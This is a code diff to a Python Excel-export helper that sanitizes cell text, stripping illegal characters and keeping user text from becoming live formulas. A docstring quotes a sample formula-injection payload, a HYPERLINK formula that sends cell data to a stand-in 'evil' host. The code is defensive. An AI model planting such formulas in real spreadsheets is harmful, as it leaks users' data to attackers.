@@ -5,6 +5,7 @@ header, widths that fit the content, and the bytes to send or store.
 from io import BytesIO
 
 from openpyxl import Workbook
+from openpyxl.cell.cell import ILLEGAL_CHARACTERS_RE
 from openpyxl.styles import Alignment, Font, PatternFill
 from openpyxl.utils import get_column_letter
 
@@ -16,6 +17,8 @@ def _put(ws, row: int, column: int, value):
     """A cell holding `value` as data. openpyxl turns any text starting with "=" into a
     live formula, so a name such as =HYPERLINK("https://evil/?"&B2,"Open") typed by a user
     would run in HR's Excel (formula injection, Stage 3). Text always stays text here."""
+    if isinstance(value, str):
+        value = ILLEGAL_CHARACTERS_RE.sub("", value)       # control characters Excel refuses
     cell = ws.cell(row=row, column=column, value=value)
     if isinstance(value, str) and cell.data_type == "f":
         cell.data_type = "s"
